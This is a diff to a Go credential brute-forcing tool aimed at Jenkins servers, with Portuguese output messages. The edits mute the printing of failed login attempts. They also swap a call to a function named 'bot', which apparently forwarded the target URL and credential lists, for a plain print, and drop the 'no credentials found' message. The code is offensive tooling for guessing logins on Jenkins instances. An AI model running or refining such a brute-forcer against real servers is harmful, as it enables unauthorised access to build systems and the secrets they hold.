@@ -254,10 +254,14 @@ func BruteForce(jenkinsURL string, users []string, passwords []string) bool {
 						a.index, total, a.user, a.pass, resp.StatusCode, location)
 					found = true
 				} else {
-					fmt.Printf("  [%d/%d] ❌ FALHA  | %s:%s (HTTP %d, Location: %s)\n",
-						a.index, total, a.user, a.pass, resp.StatusCode, location)
+
+//					fmt.Printf("  [%d/%d] ❌ FALHA  | %s:%s (HTTP %d, Location: %s)\n",
+
+//						a.index, total, a.user, a.pass, resp.StatusCode, location)
 				}
+
 				mu.Unlock()
+
 
 				time.Sleep(200 * time.Millisecond)
 			}
@@ -312,16 +316,20 @@ func jenk(jenk_url   string ) {
 
 
 
-bot (  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
+fmt.Println (  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
  
 
 
 
 	} else {
-		fmt.Println("\n❌ Nenhuma credencial encontrada.")
 
 
-fmt.Println(  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
+
+return
+
+//		fmt.Println("\n❌ Nenhuma credencial encontrada.")
+ 
+//fmt.Println(  jenk_url + ":" + strings.Join(users, ",") + ":" + strings.Join(passwords, ","))
 
 
 	}
